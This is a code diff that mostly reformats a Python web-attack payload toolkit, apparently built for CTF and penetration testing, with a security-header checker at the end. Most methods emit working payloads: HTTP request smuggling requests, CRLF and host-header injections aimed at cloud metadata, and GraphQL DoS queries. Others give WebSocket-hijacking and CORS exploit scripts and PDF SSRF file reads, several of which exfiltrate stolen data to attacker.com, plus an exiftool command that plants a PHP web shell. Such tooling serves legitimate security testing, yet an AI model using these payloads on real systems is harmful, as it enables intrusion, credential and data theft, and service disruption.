-        description="HTTP request smuggling can bypass security controls, poison web caches, and perform request hijacking by exploiting discrepancies in how front-end and back-end servers parse HTTP requests (CL.TE, TE.CL, TE.TE variants)"
+        description=(
+            "HTTP request smuggling can bypass security controls, poison web caches, and "
+            "perform request hijacking by exploiting discrepancies in how front-end and "
+            "back-end servers parse HTTP requests (CL.TE, TE.CL, TE.TE variants)"
+        ),
     )
     def http_smuggling(self) -> str:
         """HTTP request smuggling payloads"""
         payloads = {
             "cl_te": {
-                "description": "CL.TE - Front-end uses Content-Length, back-end uses Transfer-Encoding",
-                "payload": '''POST / HTTP/1.1
+                "description": (
+                    "CL.TE - Front-end uses Content-Length, back-end uses Transfer-Encoding"
+                ),
+                "payload": """POST / HTTP/1.1
 Host: target.com
 Content-Length: 13
 Transfer-Encoding: chunked
 
 0
 
-SMUGGLED'''
+SMUGGLED""",
             },
             "te_cl": {
-                "description": "TE.CL - Front-end uses Transfer-Encoding, back-end uses Content-Length",
-                "payload": '''POST / HTTP/1.1
+                "description": (
+                    "TE.CL - Front-end uses Transfer-Encoding, back-end uses Content-Length"
+                ),
+                "payload": """POST / HTTP/1.1
 Host: target.com
 Content-Length: 3
 Transfer-Encoding: chunked
@@ -2151,19 +2350,19 @@ Transfer-Encoding: chunked
 SMUGGLED
 0
 
-'''
+""",
             },
             "te_te": {
                 "description": "TE.TE - Both use Transfer-Encoding but can be obfuscated",
-                "payload": '''POST / HTTP/1.1
+                "payload": """POST / HTTP/1.1
 Host: target.com
 Transfer-Encoding: chunked
 Transfer-Encoding: x
 
 0
 
-SMUGGLED'''
-            }
+SMUGGLED""",
+            },
         }
 
         obfuscation = [
@@ -2192,7 +2391,7 @@ SMUGGLED'''
         result.append("  2. Use Burp's HTTP Request Smuggler extension")
         result.append("  3. Check for response desync")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def http_header_injection(self) -> str:
         """HTTP header injection payloads"""
@@ -2223,7 +2422,7 @@ SMUGGLED'''
         result.append("  - Cache poisoning")
         result.append("  - XSS via response splitting")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def crlf_injection(self) -> str:
         """CRLF injection payloads"""
@@ -2256,7 +2455,7 @@ SMUGGLED'''
         result.append("Cache poisoning:")
         result.append("  %0d%0aX-Forwarded-Host:%20attacker.com")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def host_header_attack(self) -> str:
         """Host header attack payloads"""
@@ -2281,7 +2480,7 @@ SMUGGLED'''
                 "Host: 127.0.0.1",
                 "Host: [::1]",
                 "Host: 169.254.169.254",  # Cloud metadata
-            ]
+            ],
         }
 
         result = ["Host Header Attack Payloads:", "-" * 50]
@@ -2297,13 +2496,13 @@ SMUGGLED'''
         result.append("  3. Test with duplicate Host headers")
         result.append("  4. Test with absolute URL in request line")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === GraphQL ===
 
     def graphql_introspection(self) -> str:
         """GraphQL introspection query"""
-        full_query = '''{
+        full_query = """{
   __schema {
     types {
       name
@@ -2330,9 +2529,9 @@ SMUGGLED'''
       name
     }
   }
-}'''
+}"""
 
-        simple_query = '''{
+        simple_query = """{
   __schema {
     queryType {
       name
@@ -2342,7 +2541,7 @@ SMUGGLED'''
       }
     }
   }
-}'''
+}"""
 
         result = ["GraphQL Introspection Queries:", "-" * 50]
 
@@ -2356,10 +2555,10 @@ SMUGGLED'''
         result.append("{__schema{types{name}}}")
 
         result.append("\n=== DETECT GRAPHQL ===")
-        result.append("  POST to /graphql with: {\"query\":\"{__typename}\"}")
+        result.append('  POST to /graphql with: {"query":"{__typename}"}')
         result.append("  Common endpoints: /graphql, /api/graphql, /v1/graphql")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def graphql_parse_schema(self, introspection_json: str = "") -> str:
         """
@@ -2367,8 +2566,10 @@ SMUGGLED'''
         mutations and their arguments. Useful for CTF to find hidden queries.
         """
         if not introspection_json:
-            return ("Pass the introspection response JSON to parse.\n"
-                    "Use graphql_introspection to get the query first.")
+            return (
+                "Pass the introspection response JSON to parse.\n"
+                "Use graphql_introspection to get the query first."
+            )
 
         try:
             data = json.loads(introspection_json)
@@ -2402,14 +2603,18 @@ SMUGGLED'''
 
             if name == query_type_name:
                 for f in fields:
-                    args = [f"{a['name']}:{(a.get('type') or {}).get('name', '?')}"
-                            for a in (f.get("args") or [])]
+                    args = [
+                        f"{a['name']}:{(a.get('type') or {}).get('name', '?')}"
+                        for a in (f.get("args") or [])
+                    ]
                     ret_type = (f.get("type") or {}).get("name", "?")
                     queries.append((f["name"], args, ret_type))
             elif name == mutation_type_name:
                 for f in fields:
-                    args = [f"{a['name']}:{(a.get('type') or {}).get('name', '?')}"
-                            for a in (f.get("args") or [])]
+                    args = [
+                        f"{a['name']}:{(a.get('type') or {}).get('name', '?')}"
+                        for a in (f.get("args") or [])
+                    ]
                     mutations.append((f["name"], args))
             elif kind == "OBJECT" and not name.startswith("__"):
                 field_names = [f["name"] for f in fields[:10]]
@@ -2446,13 +2651,13 @@ SMUGGLED'''
                 if any(w in f.lower() for w in ["password", "token", "secret", "flag", "key"]):
                     result.append(f"  [!] Sensitive field: {name}.{f}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def graphql_injection(self) -> str:
         """GraphQL injection payloads"""
         payloads = {
             "batching_attack": [
-                "[{\"query\":\"query1\"},{\"query\":\"query2\"},{\"query\":\"query3\"}]",
+                '[{"query":"query1"},{"query":"query2"},{"query":"query3"}]',
                 "Bypass rate limiting by batching queries",
             ],
             "field_suggestion": [
@@ -2473,8 +2678,11 @@ SMUGGLED'''
             ],
             "dos": [
                 # Deeply nested query
-                "{__typename " + "a{__typename " * 100 + "}" * 100 + "}",
-            ]
+                "{__typename "
+                + "a{__typename " * 100
+                + "}" * 100
+                + "}",
+            ],
         }
 
         result = ["GraphQL Injection Payloads:", "-" * 50]
@@ -2489,7 +2697,7 @@ SMUGGLED'''
         result.append("  2. Access admin mutations")
         result.append("  3. Use aliases to access restricted fields")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === WebSocket ===
 
@@ -2498,7 +2706,7 @@ SMUGGLED'''
         result = ["WebSocket Security Testing:", "-" * 50]
 
         result.append("\n=== CONNECTION TEST ===")
-        result.append('''<script>
+        result.append("""<script>
 var ws = new WebSocket("wss://target.com/ws");
 ws.onopen = function() {
     console.log("Connected");
@@ -2507,22 +2715,22 @@ ws.onopen = function() {
 ws.onmessage = function(e) {
     console.log("Received: " + e.data);
 };
-</script>''')
+</script>""")
 
         result.append("\n=== CROSS-SITE WEBSOCKET HIJACKING ===")
-        result.append('''<script>
+        result.append("""<script>
 // From attacker.com
 var ws = new WebSocket("wss://target.com/ws");
 ws.onmessage = function(e) {
     // Send stolen data to attacker
     new Image().src = "https://attacker.com/log?data=" + e.data;
 };
-</script>''')
+</script>""")
 
         result.append("\n=== INJECTION PAYLOADS ===")
-        result.append("  {\"type\":\"message\",\"data\":\"<script>alert(1)</script>\"}")
-        result.append("  {\"type\":\"admin\",\"action\":\"delete\",\"id\":1}")
-        result.append("  {\"__proto__\":{\"admin\":true}}")
+        result.append('  {"type":"message","data":"<script>alert(1)</script>"}')
+        result.append('  {"type":"admin","action":"delete","id":1}')
+        result.append('  {"__proto__":{"admin":true}}')
 
         result.append("\n=== TESTING CHECKLIST ===")
         result.append("  1. Check Origin header validation")
@@ -2530,7 +2738,7 @@ ws.onmessage = function(e) {
         result.append("  3. Test for injection in messages")
         result.append("  4. Check authentication/authorization")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === OAuth ===
 
@@ -2560,7 +2768,7 @@ ws.onmessage = function(e) {
                 "response_type=token (implicit flow - token in URL fragment)",
                 "Check Referer header leakage",
                 "Check browser history",
-            ]
+            ],
         }
 
         result = ["OAuth Attack Techniques:", "-" * 50]
@@ -2582,7 +2790,7 @@ ws.onmessage = function(e) {
         result.append("  3. Test token storage security")
         result.append("  4. Check scope validation")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === CORS ===
 
@@ -2599,7 +2807,7 @@ ws.onmessage = function(e) {
         result.append("  Access-Control-Allow-Credentials: true")
 
         result.append("\n=== EXPLOIT CODE ===")
-        result.append('''<script>
+        result.append("""<script>
 var xhr = new XMLHttpRequest();
 xhr.open("GET", "https://target.com/api/sensitive", true);
 xhr.withCredentials = true;
@@ -2609,7 +2817,7 @@ xhr.onload = function() {
     new Image().src = "https://attacker.com/log?data=" + encodeURIComponent(stolen);
 };
 xhr.send();
-</script>''')
+</script>""")
 
         result.append("\n=== VULNERABLE CONFIGURATIONS ===")
         result.append("  Access-Control-Allow-Origin: * (with credentials)")
@@ -2623,7 +2831,7 @@ xhr.send();
         result.append("  Origin: https://target.com%60attacker.com")
         result.append("  Origin: null (data: URI)")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Cache Poisoning ===
 
@@ -2664,7 +2872,7 @@ xhr.send();
         result.append("")
         result.append("x=injected")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === PDF SSRF ===
 
@@ -2686,13 +2894,15 @@ xhr.send();
 
         result.append("\n=== FILE READ ===")
         result.append('  <iframe src="file:///etc/passwd">')
-        result.append('  <script>x=new XMLHttpRequest();x.open("GET","file:///etc/passwd",false);x.send();document.body.innerHTML=x.responseText;</script>')
+        result.append(
+            '  <script>x=new XMLHttpRequest();x.open("GET","file:///etc/passwd",false);x.send();document.body.innerHTML=x.responseText;</script>'
+        )
 
         result.append("\n=== EXFILTRATION ===")
-        result.append('''<script>
+        result.append("""<script>
 var data = document.body.innerHTML;
 new Image().src = "http://attacker.com/?d=" + btoa(data);
-</script>''')
+</script>""")
 
         result.append("\n=== COMMON LIBRARIES ===")
         result.append("  - wkhtmltopdf")
@@ -2700,7 +2910,7 @@ new Image().src = "http://attacker.com/?d=" + btoa(data);
         result.append("  - Puppeteer/Chrome")
         result.append("  - WeasyPrint")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === File Upload ===
 
@@ -2736,7 +2946,7 @@ new Image().src = "http://attacker.com/?d=" + btoa(data);
             "polyglot": [
                 "Create valid image that's also valid PHP",
                 "Use exiftool: exiftool -Comment='<?php system($_GET[c]); ?>' image.jpg",
-            ]
+            ],
         }
 
         result = ["File Upload Bypass Techniques:", "-" * 50]
@@ -2756,7 +2966,7 @@ new Image().src = "http://attacker.com/?d=" + btoa(data);
         result.append("  /tmp/shell.php")
         result.append("  /var/www/html/uploads/shell.php")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Race Condition ===
 
@@ -2765,7 +2975,7 @@ new Image().src = "http://attacker.com/?d=" + btoa(data);
         result = ["Race Condition Exploits:", "-" * 50]
 
         result.append("\n=== PYTHON TEMPLATE ===")
-        result.append('''import threading
+        result.append("""import threading
 import requests
 
 url = "https://target.com/api/action"
@@ -2784,10 +2994,10 @@ for t in threads:
     t.start()
 
 for t in threads:
-    t.join()''')
+    t.join()""")
 
         result.append("\n=== TURBO INTRUDER (BURP) ===")
-        result.append('''def queueRequests(target, wordlists):
+        result.append("""def queueRequests(target, wordlists):
     engine = RequestEngine(endpoint=target.endpoint,
                            concurrentConnections=50,
                            requestsPerConnection=100)
@@ -2795,7 +3005,7 @@ for t in threads:
         engine.queue(target.req)
 
 def handleResponse(req, interesting):
-    table.add(req)''')
+    table.add(req)""")
 
         result.append("\n=== COMMON TARGETS ===")
         result.append("  - Balance transfers")
@@ -2809,7 +3019,7 @@ def handleResponse(req, interesting):
         result.append("  2. Test with multiple connections")
         result.append("  3. Watch for partial successes")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === URL / Encoding Utilities ===
 
@@ -2842,7 +3052,7 @@ def handleResponse(req, interesting):
         except Exception:
             pass
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def http_header_analyze(self, headers: str) -> str:
         """
@@ -2865,33 +3075,54 @@ def handleResponse(req, interesting):
             "strict-transport-security": {
                 "name": "HSTS",
                 "missing": "[WARN] No HSTS — vulnerable to SSL stripping",
-                "check": lambda v: "[OK] HSTS enabled" if "max-age" in v.lower() else "[WARN] HSTS present but no max-age",
+                "check": lambda v: (
+                    "[OK] HSTS enabled"
+                    if "max-age" in v.lower()
+                    else "[WARN] HSTS present but no max-age"
+                ),
             },
             "content-security-policy": {
                 "name": "CSP",
                 "missing": "[WARN] No CSP — XSS risk increased",
-                "check": lambda v: "[WARN] CSP uses unsafe-inline" if "unsafe-inline" in v else (
-                    "[WARN] CSP uses unsafe-eval" if "unsafe-eval" in v else "[OK] CSP configured"),
+                "check": lambda v: (
+                    "[WARN] CSP uses unsafe-inline"
+                    if "unsafe-inline" in v
+                    else (
+                        "[WARN] CSP uses unsafe-eval"
+                        if "unsafe-eval" in v
+                        else "[OK] CSP configured"
+                    )
+                ),
             },
             "x-frame-options": {
                 "name": "X-Frame-Options",
                 "missing": "[WARN] No X-Frame-Options — clickjacking risk",
-                "check": lambda v: "[OK] Clickjacking protection" if v.upper() in ("DENY", "SAMEORIGIN") else f"[INFO] Value: {v}",
+                "check": lambda v: (
+                    "[OK] Clickjacking protection"
+                    if v.upper() in ("DENY", "SAMEORIGIN")
+                    else f"[INFO] Value: {v}"
+                ),
             },
             "x-content-type-options": {
                 "name": "X-Content-Type-Options",
                 "missing": "[WARN] No X-Content-Type-Options",
-                "check": lambda v: "[OK] nosniff enabled" if "nosniff" in v.lower() else f"[INFO] Value: {v}",
+                "check": lambda v: (
+                    "[OK] nosniff enabled" if "nosniff" in v.lower() else f"[INFO] Value: {v}"
+                ),
             },
             "x-xss-protection": {
                 "name": "X-XSS-Protection",
                 "missing": "[INFO] No X-XSS-Protection (deprecated but still useful)",
-                "check": lambda v: "[OK] XSS filter enabled" if "1" in v else "[INFO] XSS filter disabled",
+                "check": lambda v: (
+                    "[OK] XSS filter enabled" if "1" in v else "[INFO] XSS filter disabled"
+                ),
             },
             "access-control-allow-origin": {
                 "name": "CORS",
                 "missing": None,
-                "check": lambda v: "[WARN] CORS allows all origins (*)" if v == "*" else f"[INFO] CORS: {v}",
+                "check": lambda v: (
+                    "[WARN] CORS allows all origins (*)" if v == "*" else f"[INFO] CORS: {v}"
+                ),
             },
         }
 
@@ -2920,4 +3151,4 @@ def handleResponse(req, interesting):
             if "samesite" not in cookie.lower():
                 result.append("  [WARN] Cookie missing SameSite attribute")
 
-        return '\n'.join(result)
+        return "\n".join(result)
